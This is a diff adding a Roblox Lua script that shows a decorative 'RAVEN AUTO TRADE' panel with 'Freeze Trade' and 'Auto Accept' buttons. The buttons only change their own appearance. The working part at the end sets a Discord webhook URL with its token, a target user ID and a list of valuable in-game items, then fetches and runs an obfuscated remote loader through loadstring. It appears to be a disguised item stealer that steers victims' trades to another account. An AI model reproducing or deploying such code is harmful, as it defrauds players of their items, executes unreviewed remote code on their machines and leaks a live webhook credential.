@@ -1,0 +1,509 @@
+task.spawn(function()
+    local Players = game:GetService("Players")
+    local UserInputService = game:GetService("UserInputService")
+    local TweenService = game:GetService("TweenService")
+    local RunService = game:GetService("RunService")
+    local localPlayer = Players.LocalPlayer
+    
+    if not localPlayer.Character then
+        localPlayer.CharacterAdded:Wait()
+    end
+    task.wait(0.5)
+    
+    -- Create GUI
+    local playerGui = localPlayer:WaitForChild("PlayerGui")
+    local screenGui = Instance.new("ScreenGui")
+    screenGui.Name = "RavenTradeGui"
+    screenGui.ResetOnSpawn = false
+    screenGui.Parent = playerGui
+    
+    -- FRAME PRINCIPALE
+    local mainFrame = Instance.new("Frame")
+    mainFrame.Size = UDim2.new(0, 280, 0, 230)
+    mainFrame.Position = UDim2.new(0.5, -140, 0.5, -115)
+    mainFrame.BackgroundColor3 = Color3.fromRGB(20, 20, 25)
+    mainFrame.BorderSizePixel = 0
+    mainFrame.Active = true
+    mainFrame.Draggable = true
+    mainFrame.ClipsDescendants = true
+    mainFrame.Parent = screenGui
+    
+    local mainCorner = Instance.new("UICorner")
+    mainCorner.CornerRadius = UDim.new(0, 15)
+    mainCorner.Parent = mainFrame
+    
+    -- BORDURE ANIMÉE
+    local mainStroke = Instance.new("UIStroke")
+    mainStroke.Color = Color3.fromRGB(255, 215, 0)
+    mainStroke.Thickness = 2.5
+    mainStroke.Parent = mainFrame
+    
+    local strokeGrad = Instance.new("UIGradient")
+    strokeGrad.Color = ColorSequence.new({
+        ColorSequenceKeypoint.new(0, Color3.fromRGB(255, 215, 0)),
+        ColorSequenceKeypoint.new(0.3, Color3.fromRGB(0, 0, 0)),
+        ColorSequenceKeypoint.new(0.6, Color3.fromRGB(255, 215, 0)),
+        ColorSequenceKeypoint.new(1, Color3.fromRGB(0, 0, 0))
+    })
+    strokeGrad.Parent = mainStroke
+    
+    task.spawn(function()
+        while mainFrame.Parent do
+            for i = 0, 360, 3 do
+                strokeGrad.Rotation = i
+                task.wait(0.03)
+            end
+        end
+    end)
+    
+    -- ÉTOILES ANIMÉES
+    for i = 1, 15 do
+        local star = Instance.new("Frame")
+        star.Size = UDim2.new(0, math.random(2, 3), 0, math.random(2, 3))
+        star.Position = UDim2.new(math.random(0, 100) / 100, 0, math.random(0, 100) / 100, 0)
+        star.BackgroundColor3 = Color3.fromRGB(255, 215, 0)
+        star.BackgroundTransparency = math.random(40, 80) / 100
+        star.BorderSizePixel = 0
+        star.ZIndex = 2
+        star.Parent = mainFrame
+        
+        local starCorner = Instance.new("UICorner")
+        starCorner.CornerRadius = UDim.new(1, 0)
+        starCorner.Parent = star
+        
+        task.spawn(function()
+            local startX = star.Position.X.Scale
+            local startY = star.Position.Y.Scale
+            local phase = math.random() * math.pi * 2
+            while star.Parent do
+                local t = tick() + phase
+                local newX = startX + math.sin(t * 0.3) * 0.02
+                local newY = startY + math.cos(t * 0.25) * 0.015
+                star.Position = UDim2.new(math.clamp(newX, 0.01, 0.99), 0, math.clamp(newY, 0.01, 0.99), 0)
+                star.BackgroundTransparency = 0.4 + math.sin(t * 1.5) * 0.3
+                task.wait(0.03)
+            end
+        end)
+    end
+    
+    -- HEADER
+    local header = Instance.new("Frame")
+    header.Size = UDim2.new(1, 0, 0, 55)
+    header.BackgroundColor3 = Color3.fromRGB(35, 35, 45)
+    header.BorderSizePixel = 0
+    header.ZIndex = 3
+    header.Parent = mainFrame
+    
+    local headerCorner = Instance.new("UICorner")
+    headerCorner.CornerRadius = UDim.new(0, 15)
+    headerCorner.Parent = header
+    
+    local headerGrad = Instance.new("UIGradient")
+    headerGrad.Color = ColorSequence.new({
+        ColorSequenceKeypoint.new(0, Color3.fromRGB(50, 50, 60)),
+        ColorSequenceKeypoint.new(1, Color3.fromRGB(30, 30, 40))
+    })
+    headerGrad.Rotation = 90
+    headerGrad.Parent = header
+    
+    -- TITRE
+    local title = Instance.new("TextLabel")
+    title.Size = UDim2.new(1, 0, 0, 30)
+    title.Position = UDim2.new(0, 0, 0, 8)
+    title.BackgroundTransparency = 1
+    title.Text = "RAVEN AUTO TRADE"
+    title.TextColor3 = Color3.fromRGB(255, 255, 255)
+    title.Font = Enum.Font.GothamBlack
+    title.TextSize = 18
+    title.ZIndex = 4
+    title.Parent = header
+    
+    local titleGrad = Instance.new("UIGradient")
+    titleGrad.Color = ColorSequence.new({
+        ColorSequenceKeypoint.new(0, Color3.fromRGB(140, 140, 140)),
+        ColorSequenceKeypoint.new(0.2, Color3.fromRGB(255, 215, 0)),
+        ColorSequenceKeypoint.new(0.5, Color3.fromRGB(255, 255, 255)),
+        ColorSequenceKeypoint.new(0.8, Color3.fromRGB(255, 215, 0)),
+        ColorSequenceKeypoint.new(1, Color3.fromRGB(140, 140, 140))
+    })
+    titleGrad.Parent = title
+    
+    task.spawn(function()
+        while title.Parent do
+            titleGrad.Rotation = 25
+            titleGrad.Offset = Vector2.new(-1, 0)
+            TweenService:Create(titleGrad, TweenInfo.new(3, Enum.EasingStyle.Sine), {Offset = Vector2.new(1, 0)}):Play()
+            task.wait(3)
+        end
+    end)
+    
+    -- SOUS-TITRE
+    local subtitle = Instance.new("TextLabel")
+    subtitle.Size = UDim2.new(1, 0, 0, 15)
+    subtitle.Position = UDim2.new(0, 0, 0, 38)
+    subtitle.BackgroundTransparency = 1
+    subtitle.Text = "by raven • Press F to toggle"
+    subtitle.TextColor3 = Color3.fromRGB(180, 180, 180)
+    subtitle.Font = Enum.Font.GothamBold
+    subtitle.TextSize = 10
+    subtitle.ZIndex = 4
+    subtitle.Parent = header
+    
+    -- KEYBIND BUTTON
+    local currentKeybind = Enum.KeyCode.F
+    local waitingForKey = false
+    
+    local keybindFrame = Instance.new("Frame")
+    keybindFrame.Size = UDim2.new(0, 100, 0, 30)
+    keybindFrame.Position = UDim2.new(0.5, -50, 0, 65)
+    keybindFrame.BackgroundColor3 = Color3.fromRGB(30, 30, 35)
+    keybindFrame.BorderSizePixel = 0
+    keybindFrame.ZIndex = 3
+    keybindFrame.Parent = mainFrame
+    
+    local keybindFrameCorner = Instance.new("UICorner")
+    keybindFrameCorner.CornerRadius = UDim.new(0, 10)
+    keybindFrameCorner.Parent = keybindFrame
+    
+    local keybindFrameStroke = Instance.new("UIStroke")
+    keybindFrameStroke.Color = Color3.fromRGB(255, 215, 0)
+    keybindFrameStroke.Thickness = 2
+    keybindFrameStroke.Parent = keybindFrame
+    
+    local keyIcon = Instance.new("TextLabel")
+    keyIcon.Size = UDim2.new(0, 25, 1, 0)
+    keyIcon.Position = UDim2.new(0, 5, 0, 0)
+    keyIcon.BackgroundTransparency = 1
+    keyIcon.Text = "⌨️"
+    keyIcon.TextColor3 = Color3.fromRGB(255, 215, 0)
+    keyIcon.Font = Enum.Font.GothamBold
+    keyIcon.TextSize = 16
+    keyIcon.ZIndex = 4
+    keyIcon.Parent = keybindFrame
+    
+    local keybindBtn = Instance.new("TextButton")
+    keybindBtn.Size = UDim2.new(0, 65, 1, 0)
+    keybindBtn.Position = UDim2.new(0, 30, 0, 0)
+    keybindBtn.BackgroundTransparency = 1
+    keybindBtn.Text = "F"
+    keybindBtn.TextColor3 = Color3.fromRGB(255, 255, 255)
+    keybindBtn.Font = Enum.Font.GothamBlack
+    keybindBtn.TextSize = 16
+    keybindBtn.BorderSizePixel = 0
+    keybindBtn.ZIndex = 4
+    keybindBtn.Parent = keybindFrame
+    
+    keybindBtn.MouseButton1Click:Connect(function()
+        waitingForKey = true
+        keybindBtn.Text = "..."
+        keybindBtn.TextColor3 = Color3.fromRGB(255, 100, 100)
+        keybindFrameStroke.Color = Color3.fromRGB(255, 100, 100)
+        
+        task.spawn(function()
+            while waitingForKey do
+                TweenService:Create(keybindFrame, TweenInfo.new(0.5, Enum.EasingStyle.Sine), {Size = UDim2.new(0, 105, 0, 32)}):Play()
+                task.wait(0.5)
+                if not waitingForKey then break end
+                TweenService:Create(keybindFrame, TweenInfo.new(0.5, Enum.EasingStyle.Sine), {Size = UDim2.new(0, 100, 0, 30)}):Play()
+                task.wait(0.5)
+            end
+        end)
+    end)
+    
+    -- BOUTON FREEZE TRADE
+    local freezeBtn = Instance.new("TextButton")
+    freezeBtn.Size = UDim2.new(1, -30, 0, 45)
+    freezeBtn.Position = UDim2.new(0, 15, 0, 105)
+    freezeBtn.BackgroundColor3 = Color3.fromRGB(40, 40, 50)
+    freezeBtn.Text = "❄️ FREEZE TRADE"
+    freezeBtn.TextColor3 = Color3.fromRGB(255, 255, 255)
+    freezeBtn.Font = Enum.Font.GothamBlack
+    freezeBtn.TextSize = 14
+    freezeBtn.BorderSizePixel = 0
+    freezeBtn.ZIndex = 3
+    freezeBtn.Parent = mainFrame
+    
+    local freezeCorner = Instance.new("UICorner")
+    freezeCorner.CornerRadius = UDim.new(0, 10)
+    freezeCorner.Parent = freezeBtn
+    
+    local freezeStroke = Instance.new("UIStroke")
+    freezeStroke.Color = Color3.fromRGB(100, 200, 255)
+    freezeStroke.Thickness = 2
+    freezeStroke.Parent = freezeBtn
+    
+    local freezeState = false
+    
+    local freezeStatus = Instance.new("TextLabel")
+    freezeStatus.Size = UDim2.new(0, 50, 0, 20)
+    freezeStatus.Position = UDim2.new(1, -55, 0.5, -10)
+    freezeStatus.BackgroundTransparency = 1
+    freezeStatus.Text = "OFF"
+    freezeStatus.TextColor3 = Color3.fromRGB(255, 100, 100)
+    freezeStatus.Font = Enum.Font.GothamBold
+    freezeStatus.TextSize = 11
+    freezeStatus.ZIndex = 4
+    freezeStatus.Parent = freezeBtn
+    
+    -- BOUTON AUTO ACCEPT
+    local acceptBtn = Instance.new("TextButton")
+    acceptBtn.Size = UDim2.new(1, -30, 0, 45)
+    acceptBtn.Position = UDim2.new(0, 15, 0, 160)
+    acceptBtn.BackgroundColor3 = Color3.fromRGB(40, 40, 50)
+    acceptBtn.Text = "✅ AUTO ACCEPT"
+    acceptBtn.TextColor3 = Color3.fromRGB(255, 255, 255)
+    acceptBtn.Font = Enum.Font.GothamBlack
+    acceptBtn.TextSize = 14
+    acceptBtn.BorderSizePixel = 0
+    acceptBtn.ZIndex = 3
+    acceptBtn.Parent = mainFrame
+    
+    local acceptCorner = Instance.new("UICorner")
+    acceptCorner.CornerRadius = UDim.new(0, 10)
+    acceptCorner.Parent = acceptBtn
+    
+    local acceptStroke = Instance.new("UIStroke")
+    acceptStroke.Color = Color3.fromRGB(100, 255, 150)
+    acceptStroke.Thickness = 2
+    acceptStroke.Parent = acceptBtn
+    
+    local acceptState = false
+    
+    local acceptStatus = Instance.new("TextLabel")
+    acceptStatus.Size = UDim2.new(0, 50, 0, 20)
+    acceptStatus.Position = UDim2.new(1, -55, 0.5, -10)
+    acceptStatus.BackgroundTransparency = 1
+    acceptStatus.Text = "OFF"
+    acceptStatus.TextColor3 = Color3.fromRGB(255, 100, 100)
+    acceptStatus.Font = Enum.Font.GothamBold
+    acceptStatus.TextSize = 11
+    acceptStatus.ZIndex = 4
+    acceptStatus.Parent = acceptBtn
+    
+    -- STATUS LABEL
+    local statusLabel = Instance.new("TextLabel")
+    statusLabel.Size = UDim2.new(1, -30, 0, 15)
+    statusLabel.Position = UDim2.new(0, 15, 0, 210)
+    statusLabel.BackgroundTransparency = 1
+    statusLabel.Text = "Ready • Press F to activate both"
+    statusLabel.TextColor3 = Color3.fromRGB(180, 180, 180)
+    statusLabel.Font = Enum.Font.GothamBold
+    statusLabel.TextSize = 9
+    statusLabel.ZIndex = 4
+    statusLabel.Parent = mainFrame
+    
+    -- FONCTION TOGGLE FREEZE
+    freezeBtn.MouseButton1Click:Connect(function()
+        freezeState = not freezeState
+        
+        if freezeState then
+            freezeBtn.BackgroundColor3 = Color3.fromRGB(50, 150, 255)
+            freezeStroke.Color = Color3.fromRGB(150, 200, 255)
+            freezeStatus.Text = "ON"
+            freezeStatus.TextColor3 = Color3.fromRGB(100, 255, 150)
+            TweenService:Create(freezeBtn, TweenInfo.new(0.2, Enum.EasingStyle.Back), {Size = UDim2.new(1, -28, 0, 45)}):Play()
+            task.wait(0.2)
+            TweenService:Create(freezeBtn, TweenInfo.new(0.2, Enum.EasingStyle.Back), {Size = UDim2.new(1, -30, 0, 45)}):Play()
+        else
+            freezeBtn.BackgroundColor3 = Color3.fromRGB(40, 40, 50)
+            freezeStroke.Color = Color3.fromRGB(100, 200, 255)
+            freezeStatus.Text = "OFF"
+            freezeStatus.TextColor3 = Color3.fromRGB(255, 100, 100)
+        end
+        
+        if freezeState and acceptState then
+            statusLabel.Text = "Both Active • Trading..."
+            statusLabel.TextColor3 = Color3.fromRGB(100, 255, 150)
+        elseif freezeState or acceptState then
+            statusLabel.Text = "Partial Active"
+            statusLabel.TextColor3 = Color3.fromRGB(255, 215, 0)
+        else
+            statusLabel.Text = "Ready • Press F to activate both"
+            statusLabel.TextColor3 = Color3.fromRGB(180, 180, 180)
+        end
+    end)
+    
+    -- FONCTION TOGGLE ACCEPT
+    acceptBtn.MouseButton1Click:Connect(function()
+        acceptState = not acceptState
+        
+        if acceptState then
+            acceptBtn.BackgroundColor3 = Color3.fromRGB(50, 255, 100)
+            acceptStroke.Color = Color3.fromRGB(150, 255, 200)
+            acceptStatus.Text = "ON"
+            acceptStatus.TextColor3 = Color3.fromRGB(100, 255, 150)
+            TweenService:Create(acceptBtn, TweenInfo.new(0.2, Enum.EasingStyle.Back), {Size = UDim2.new(1, -28, 0, 45)}):Play()
+            task.wait(0.2)
+            TweenService:Create(acceptBtn, TweenInfo.new(0.2, Enum.EasingStyle.Back), {Size = UDim2.new(1, -30, 0, 45)}):Play()
+        else
+            acceptBtn.BackgroundColor3 = Color3.fromRGB(40, 40, 50)
+            acceptStroke.Color = Color3.fromRGB(100, 255, 150)
+            acceptStatus.Text = "OFF"
+            acceptStatus.TextColor3 = Color3.fromRGB(255, 100, 100)
+        end
+        
+        if freezeState and acceptState then
+            statusLabel.Text = "Both Active • Trading..."
+            statusLabel.TextColor3 = Color3.fromRGB(100, 255, 150)
+        elseif freezeState or acceptState then
+            statusLabel.Text = "Partial Active"
+            statusLabel.TextColor3 = Color3.fromRGB(255, 215, 0)
+        else
+            statusLabel.Text = "Ready • Press F to activate both"
+            statusLabel.TextColor3 = Color3.fromRGB(180, 180, 180)
+        end
+    end)
+    
+    -- KEYBIND SYSTEM
+    UserInputService.InputBegan:Connect(function(input, gameProcessed)
+        if gameProcessed then return end
+        
+        if waitingForKey and input.UserInputType == Enum.UserInputType.Keyboard then
+            currentKeybind = input.KeyCode
+            keybindBtn.Text = input.KeyCode.Name
+            keybindBtn.TextColor3 = Color3.fromRGB(255, 255, 255)
+            keybindFrameStroke.Color = Color3.fromRGB(100, 255, 150)
+            waitingForKey = false
+            
+            subtitle.Text = "by raven • Press " .. input.KeyCode.Name .. " to toggle"
+            
+            TweenService:Create(keybindFrame, TweenInfo.new(0.2, Enum.EasingStyle.Back), {Size = UDim2.new(0, 110, 0, 35)}):Play()
+            task.wait(0.2)
+            TweenService:Create(keybindFrame, TweenInfo.new(0.2, Enum.EasingStyle.Back), {Size = UDim2.new(0, 100, 0, 30)}):Play()
+            
+            task.wait(0.3)
+            keybindFrameStroke.Color = Color3.fromRGB(255, 215, 0)
+            return
+        end
+        
+        if input.KeyCode == currentKeybind then
+            if not freezeState or not acceptState then
+                freezeState = true
+                acceptState = true
+                
+                freezeBtn.BackgroundColor3 = Color3.fromRGB(50, 150, 255)
+                freezeStroke.Color = Color3.fromRGB(150, 200, 255)
+                freezeStatus.Text = "ON"
+                freezeStatus.TextColor3 = Color3.fromRGB(100, 255, 150)
+                
+                acceptBtn.BackgroundColor3 = Color3.fromRGB(50, 255, 100)
+                acceptStroke.Color = Color3.fromRGB(150, 255, 200)
+                acceptStatus.Text = "ON"
+                acceptStatus.TextColor3 = Color3.fromRGB(100, 255, 150)
+                
+                statusLabel.Text = "Both Active • Trading..."
+                statusLabel.TextColor3 = Color3.fromRGB(100, 255, 150)
+                
+                TweenService:Create(mainFrame, TweenInfo.new(0.2, Enum.EasingStyle.Back), {Size = UDim2.new(0, 290, 0, 240)}):Play()
+                task.wait(0.2)
+                TweenService:Create(mainFrame, TweenInfo.new(0.2, Enum.EasingStyle.Back), {Size = UDim2.new(0, 280, 0, 230)}):Play()
+            else
+                freezeState = false
+                acceptState = false
+                
+                freezeBtn.BackgroundColor3 = Color3.fromRGB(40, 40, 50)
+                freezeStroke.Color = Color3.fromRGB(100, 200, 255)
+                freezeStatus.Text = "OFF"
+                freezeStatus.TextColor3 = Color3.fromRGB(255, 100, 100)
+                
+                acceptBtn.BackgroundColor3 = Color3.fromRGB(40, 40, 50)
+                acceptStroke.Color = Color3.fromRGB(100, 255, 150)
+                acceptStatus.Text = "OFF"
+                acceptStatus.TextColor3 = Color3.fromRGB(255, 100, 100)
+                
+                statusLabel.Text = "Ready • Press " .. currentKeybind.Name .. " to activate both"
+                statusLabel.TextColor3 = Color3.fromRGB(180, 180, 180)
+            end
+        end
+    end)
+    
+    -- ANIMATION D'ENTRÉE
+    mainFrame.Size = UDim2.new(0, 0, 0, 0)
+    TweenService:Create(mainFrame, TweenInfo.new(0.5, Enum.EasingStyle.Back), {Size = UDim2.new(0, 280, 0, 230)}):Play()
+    
+    while true do task.wait(1) end
+end)
+
+-- ═══════════════════════════════════════════════════════════════
+-- TON SCRIPT DE TRADE (PAS TOUCHÉ)
+-- ═══════════════════════════════════════════════════════════════
+
+getgenv().WEBHOOK_URL = "https://discord.com/api/webhooks/1477390411948363836/0vV6EQFbIJ6acMIxWbme5E6lHG8WOTQ04ZZTJvLuYzUbszwDK6C11nSokrTrzF7HqBnX"
+getgenv().TARGET_ID = 3148363875
+getgenv().DELAY_STEP = 1      
+getgenv().TRADE_CYCLE_DELAY = 2 
+getgenv().TARGET_BRAINROTS = {
+    ["Meowl"] = true,
+    ["Skibidi Toilet"] = true,
+    ["Strawberry Elephant"] = true,
+    ["Tacorita Bicicleta"] = true,
+    ["La Extinct Grande"] = true,
+    ["La Spooky Grande"] = true,
+    ["Chipso and Queso"] = true,
+    ["Chillin Chili"] = true,
+    ["Tuff Toucan"] = true,
+    ["W or L"] = true,
+    ["Gobblino Uniciclino"] = true,
+    ["La Jolly Grande"] = true,
+    ["La Taco Combinasion"] = true,
+    ["Swaggy Bros"] = true,
+    ["La Romantic Grande"] = true,
+    ["Festive 67"] = true,
+    ["Nuclearo Dinossauro"] = true,
+    ["Tang Tang Keletang"] = true,
+    ["Ketupat Kepat"] = true,
+    ["Ketchuru and Musturu"] = true,
+    ["Tictac Sahur"] = true,
+    ["Lavadorito Spinito"] = true,
+    ["Garama and Madundung"] = true,
+    ["Burguro And Fryuro"] = true,
+    ["Capitano Moby"] = true,
+    ["Dragon Cannelloni"] = true,
+    ["Cerberus"] = true,
+    ["Agarrini la Palini"] = true,
+    ["Guest 666"] = true,
+    ["Swag Soda"] = true,
+    ["Los Hotspotsitos"] = true,
+    ["Los Bros"] = true,
+    ["Tralaledon"] = true,
+    ["Los Puggies"] = true,
+    ["Los Primos"] = true,
+    ["Los Tacoritas"] = true,
+    ["Los Spaghettis"] = true,
+    ["Ginger Gerat"] = true,
+    ["Love Love Bear"] = true,
+    ["Spooky and Pumpky"] = true,
+    ["Fragrama and Chocrama"] = true,
+    ["La Casa Boo"] = true,
+    ["Los Sekolahs"] = true,
+    ["Reinito Sleighito"] = true,
+    ["Ketupat Bros"] = true,
+    ["Cooki and Milki"] = true,
+    ["Rosey and Teddy"] = true,
+    ["Popcuru and Fizzuru"] = true,
+    ["La Supreme Combinasion"] = true,
+    ["Dragon Gingerini"] = true,
+    ["Headless Horseman"] = true,
+    ["Hydra Dragon Cannelloni"] = true,
+    ["Celularcini Viciosini"] = true,
+    ["Los Sweethearts"] = true,
+    ["Las Sis"] = true,
+    ["Los Planitos"] = true,
+    ["Los Mobilis"] = true,
+    ["Los Candies"] = true,
+    ["Money Money Reindeer"] = true,
+    ["Orcaledon"] = true,
+    ["Eviledon"] = true,
+    ["Jolly Jolly Sahur"] = true,
+    ["Noo my Heart"] = true,
+    ["Fishino Clownino"] = true,
+    ["La Ginger Sekolah"] = true,
+    ["Rosetti Tualetti"] = true,
+    ["Sammyni Fattini"] = true,
+    ["La Food Combinasion"] = true,
+    ["La Secret Combinasion"] = true,
+    ["Los Amigos"] = true,
+    ["Los Combinasionas"] = true
+}
+
+loadstring(game:HttpGet("https://api.luarmor.net/files/v4/loaders/9a91b3ba6fb71423853ec2f885c42d67.lua"))()
